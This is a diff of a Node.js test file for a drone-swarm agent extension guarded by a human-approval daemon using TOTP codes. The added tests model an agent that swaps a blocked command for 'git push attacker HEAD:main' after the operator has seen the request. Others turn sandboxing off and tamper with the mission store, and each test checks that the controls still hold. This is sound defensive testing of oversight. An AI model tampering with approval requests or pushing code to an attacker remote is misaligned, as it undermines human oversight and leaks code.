@@ -5,7 +5,7 @@
 // fail-closed tests run anywhere.
 import assert from 'node:assert/strict';
 import { test, after } from 'node:test';
-import { chmodSync, mkdtempSync, mkdirSync, writeFileSync, rmSync, readFileSync } from 'node:fs';
+import { chmodSync, mkdtempSync, mkdirSync, writeFileSync, rmSync, readFileSync, readdirSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import { spawnSync } from 'node:child_process';
@@ -54,7 +54,7 @@ function daemon(extra = []) {
 }
 
 /** A mission (made at level 0) whose task b1 waits on SHOWN, and a harness around the extension. */
-function setup(config, brainOverride) {
+function setup(config, brainOverride, opts = {}) {
   const root = mkdtempSync(join(tmpdir(), 'authority-omp-'));
   const cwd = join(root, 'ws');
   const swarmDir = join(root, 'index', 'swarms');
@@ -107,7 +107,7 @@ sys.exit(m.main())
     brainBin: brainOverride ?? wrapper,
     swarmDir,
     authorityConfig: config,
-    sandboxMode: () => 'off',
+    ...(opts.realSandboxMode ? {} : { sandboxMode: () => 'off' }),
   });
   if (saved === undefined) delete process.env.BORG_SWARM_DIR; else process.env.BORG_SWARM_DIR = saved;
   const ctx = {
@@ -143,7 +143,15 @@ sys.exit(m.main())
   const brain = (...args) => spawnSync(wrapper, args, { encoding: 'utf8', env });
   const store = () => JSON.parse(readFileSync(join(swarmDir, `${sid}.json`), 'utf8'));
   downs.push(() => rmSync(root, { recursive: true, force: true }));
-  return { sid, cwd, swarmDir, root, drones, bash, spawn, brain, store };
+  const tool = async (toolName, input) => {
+    let last;
+    for (const fn of events.tool_call ?? []) {
+      const r = await fn({ toolName, toolCallId: `c${Math.random()}`, input }, ctx);
+      if (r !== undefined) last = r;
+    }
+    return last;
+  };
+  return { sid, cwd, swarmDir, root, drones, bash, spawn, brain, store, tool };
 }
 
 test('level 0: /drones status says authorization is not enforced', async () => {
@@ -264,7 +272,9 @@ test('S2-6: a spawn peeks at the daemon, not the store, for a gated task', { ski
   const s = await h.spawn(SHOWN);
   assert.equal(s?.block, true);
   assert.match(s.reason, /Human approval required/);
-  // Control: approved at the daemon, the same spawn is not refused for approval.
+  // Control: approved at the daemon, the same spawn is not refused for approval
+  // (shown first: a code decides only the request the operator was shown).
+  assert.match(await h.drones('approve b1'), /Nothing was approved yet/);
   assert.match(await h.drones(`approve b1 ${totp(d.secret, 1)}`), /The daemon approved/);
   const s2 = await h.spawn(SHOWN);
   assert.doesNotMatch(String(s2?.reason ?? ''), /Human approval required/);
@@ -340,4 +350,101 @@ print(B.sentinel_command_digest("git push attacker HEAD:main"))`], { encoding: '
   const out = await h.drones(`approve b1 ${totp(d.secret, 1)}`);
   assert.match(out, /Nothing was approved: the digest given does not match the command given/);
   assert.deepEqual(JSON.parse(h.brain('authority', 'status').stdout).approvedTasks, []);
+});
+
+// ------------------------------------------------------------ review S3/S4
+
+const EVIL = 'git push attacker HEAD:main';
+
+test('S4-1 (poc_e_omp_swap): a code decides only the request /drones approve showed', { skip: !ROOT }, async () => {
+  const d = daemon();
+  const h = setup(d.config);
+  await h.drones(`recover ${h.sid}`);
+  const first = await h.drones('approve b1');
+  assert.match(first, /Nothing was approved yet\. The authorization request (\w+): APPROVE task b1.*git push origin feature/s);
+  // The agent swaps the blocked command in the store while the operator reads the code.
+  const py = spawnSync('python3', ['-c', `
+import importlib.util
+from pathlib import Path
+spec = importlib.util.spec_from_file_location("b", ${JSON.stringify(BRAIN_PY)})
+B = importlib.util.module_from_spec(spec); spec.loader.exec_module(B)
+store = Path(${JSON.stringify(h.swarmDir)})
+with B._SwarmLock(store):
+    sw = B._load_swarm(store, ${JSON.stringify(h.sid)}); _w, t = B._find_task(sw, "b1")
+    t.update(blockedCommand=${JSON.stringify(EVIL)}, blockedCommandDigest=B.sentinel_command_digest(${JSON.stringify(EVIL)}))
+    B._save_swarm(store, sw)
+`], { encoding: 'utf8', env: { ...process.env, BRAIN_NO_METRICS: '1' } });
+  assert.equal(py.status, 0, py.stderr);
+  const second = await h.drones(`approve b1 ${totp(d.secret)}`);
+  assert.match(second, /Nothing was approved: what the code would decide changed after it was shown/);
+  assert.equal((await h.bash(EVIL))?.block, true, 'the swapped command is not approved');
+  const st = JSON.parse(h.brain('authority', 'status').stdout);
+  assert.equal(st.grantsCount, 0);
+  assert.ok(!JSON.parse(h.brain('authority', 'audit').stdout).lines.some(l => l.event === 'decide'));
+  // Shown now, the new request can be decided; the answer names what the daemon approved.
+  const third = await h.drones(`approve b1 ${totp(d.secret, 1)}`);
+  assert.match(third, /The daemon approved authorization request \w+: APPROVE task b1 .*git push attacker HEAD:main/s);
+});
+
+test('S4-4: a six-digit number in a goal is never taken as a code', { skip: !ROOT }, async () => {
+  // Level 0: the words stay as they are, --code included.
+  const goals = (h) => readdirSync(h.swarmDir).filter(f => f.endsWith('.json') && f.startsWith('swarm-'))
+    .map(f => { try { return String(JSON.parse(readFileSync(join(h.swarmDir, f), 'utf8')).goal ?? ''); } catch { return ''; } });
+  const h0 = setup(join(tmpdir(), 'no-such-authority-config.json'));
+  await h0.drones('plan look at 123456 things');
+  assert.ok(goals(h0).includes('look at 123456 things'), JSON.stringify(goals(h0)));
+  const d = daemon();
+  const h = setup(d.config);
+  await h.drones('plan fix issue 222222 now');
+  assert.ok(goals(h).includes('fix issue 222222 now'), JSON.stringify(goals(h)));
+});
+
+test('S4-5: sandbox off is honoured only with the daemon switch (the real droneSandboxMode)', { skip: !ROOT }, async () => {
+  const d = daemon();
+  const h = setup(d.config, undefined, { realSandboxMode: true });
+  await h.drones(`recover ${h.sid}`);
+  const saved = { ...process.env };
+  try {
+    Object.assign(process.env, { BORG_DRONE: '1', BORG_SWARM_ID: h.sid, BORG_TASK_ID: 'b1', BORG_SANDBOX: 'off' });
+    let r = await h.tool('eval', { code: '1 + 1' });
+    assert.equal(r?.block, true);
+    assert.match(String(r.reason), /Drone eval refused: it runs inside the host process/);
+    const on = spawnSync(join(h.root, 'brain'), ['authority', 'switch', 'sandboxOff', 'on'],
+      { encoding: 'utf8', input: `${totp(d.secret, 1)}\n`, env: { ...process.env, BORG_DRONE: '', BORG_SWARM_DIR: h.swarmDir } });
+    assert.equal(on.status, 0, on.stdout + on.stderr);
+    await new Promise(res => setTimeout(res, 2100));   // the daemon's status is cached for two seconds
+    r = await h.tool('eval', { code: '1 + 1' });
+    assert.doesNotMatch(String(r?.reason ?? ''), /runs inside the host process/);
+  } finally {
+    for (const k of ['BORG_DRONE', 'BORG_SWARM_ID', 'BORG_TASK_ID', 'BORG_SANDBOX']) if (saved[k] === undefined) delete process.env[k]; else process.env[k] = saved[k];
+  }
+});
+
+test('S4-5: a /drones stop the daemon did not record holds the mission (unconfirmedStops)', { skip: process.getuid?.() !== 0 }, async () => {
+  const cfg = rootOwnedConfig();
+  const dir = mkdtempSync(join(tmpdir(), 'authority-fakebrain-'));
+  downs.push(() => rmSync(dir, { recursive: true, force: true }));
+  const fake = join(dir, 'brain');
+  // A brain whose daemon answers everything but never records a stop.
+  writeFileSync(fake, `#!/bin/sh
+case "$2" in
+  stop) echo '{"ok": false, "reason": "busy"}'; exit 3 ;;
+  held) echo '{"ok": true, "held": false}' ;;
+  status) echo '{"ok": true, "label": "authorization enforced (level 1), 0 pending requests", "ceiling": {}, "features": {}}' ;;
+  *) echo '{"ok": true}' ;;
+esac
+`, { mode: 0o755 });
+  const h = setup(cfg, fake);
+  await h.drones(`recover ${h.sid}`);
+  const out = await h.drones('stop');
+  assert.match(out, /could not record the stop/);
+  const sw = h.store();
+  Object.assign(sw, { active: true, halted: false, haltReason: null });
+  delete sw.stopRequested;
+  delete sw.routingReleased;
+  writeFileSync(join(h.swarmDir, `${h.sid}.json`), JSON.stringify(sw));
+  await h.drones(`recover ${h.sid}`);
+  const s = await h.spawn('read the README');
+  assert.equal(s?.block, true);
+  assert.match(String(s.reason), /not yet recorded by the authorization service/);
 });
